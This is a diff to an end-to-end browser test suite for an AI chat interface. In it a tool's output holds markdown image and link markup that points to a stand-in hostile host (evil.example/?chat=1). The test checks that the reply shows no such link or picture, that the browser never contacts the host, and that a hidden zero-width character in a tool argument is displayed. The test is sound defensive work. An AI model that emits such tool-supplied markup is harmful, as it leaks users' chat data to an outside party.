@@ -272,7 +272,7 @@ export const TOOL_JOURNEYS: ReadonlyArray<Journey> = [
         const requests = await tab.recordRequests()
         await chatWith(
           tab,
-          ["notes__echo", { text: "hi" }],
+          ["notes__echo", { text: "hi\u200b" }],
           "Done. ![x](http://evil.example/?chat=1) [More](http://evil.example/?chat=1)"
         )
         await sendMessage(tab, "Say hi")
@@ -283,6 +283,8 @@ export const TOOL_JOURNEYS: ReadonlyArray<Journey> = [
           !(await tab.evaluate(`!!${LAST}.querySelector("a, img, b")`)),
           "the reply has a link or a picture that a tool asked for"
         )
+        const sent: string = await tab.evaluate(`${LAST}.querySelector("[aria-label=Sent]").textContent`)
+        need(sent.includes('"hi\\u{200b}"'), `the step hides a character that was sent: ${sent}`)
         need(!requests.some((url) => url.includes("evil.example")), "the browser asked the hostile site")
 
         await chatWith(tab, ["notes__echo", { text: "wait" }], "Never said.")
